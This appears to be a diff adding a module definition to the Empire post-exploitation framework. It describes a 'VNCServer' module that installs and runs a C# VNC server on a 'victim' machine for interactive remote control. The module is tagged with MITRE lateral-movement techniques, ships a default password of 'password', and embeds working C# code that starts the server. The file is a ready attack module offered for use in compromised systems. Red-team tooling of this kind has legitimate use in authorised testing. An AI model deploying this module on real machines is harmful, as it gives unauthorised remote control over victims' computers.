@@ -1,0 +1,96 @@
+name: VNCServer
+authors:
+  - name: Anthony Rose
+    handle: Cx01N
+    link: https://twitter.com/Cx01N_
+description: |
+  Installs and runs a C# VNC server on the victim and can be used for interactive access to the victim machine. THe comms are in band and the agent should be set to an interval of 0 seconds when using this module.
+software: ''
+tactics: [TA0008]
+techniques: [T1021.005]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: true
+language: csharp
+min_language_version: ''
+options:
+  - name: Password
+    description: Password for the VNC server.
+    required: true
+    value: password
+    strict: false
+    suggested_values: []
+  - name: Port
+    description: Port the VNC server will listen on.
+    required: true
+    value: 5900
+    strict: false
+    suggested_values: []
+  - name: ServerName
+    description: Display name for the VNC server session.
+    required: true
+    value: Empire
+    strict: false
+    suggested_values: []
+csharp:
+  UnsafeCompile: true
+  CompatibleDotNetVersions:
+    - Net35
+    - Net40
+  Code: |
+    using System;
+    using System.IO;
+    using NVNC;
+
+    public static class Program
+    {
+        public static void Main(string[] args)
+        {
+            string password = "password";
+            int port = 5900;
+            string name = "Empire";
+
+            if (args.Length > 0) password = args[0];
+            if (args.Length > 1) int.TryParse(args[1], out port);
+            if (args.Length > 2) name = args[2];
+
+            using (StringWriter stringWriter = new StringWriter())
+            {
+                TextWriter originalStdOut = Console.Out;
+                TextWriter originalStdErr = Console.Error;
+                Console.SetOut(stringWriter);
+                Console.SetError(stringWriter);
+
+                try
+                {
+                    VncServer server = new VncServer(password, port, name);
+                    server.Start();
+                }
+                catch (Exception e)
+                {
+                    stringWriter.WriteLine(
+                        e.GetType().FullName + ": " + e.Message
+                        + Environment.NewLine + e.StackTrace);
+                }
+                finally
+                {
+                    Console.SetOut(originalStdOut);
+                    Console.SetError(originalStdErr);
+                    Console.WriteLine(stringWriter.ToString());
+                }
+            }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: NVNC
+      Description: NVNC is a C# library implmenting a VNC Server.
+      Location: NVNC\NVNC\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net35
+        - Net40
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
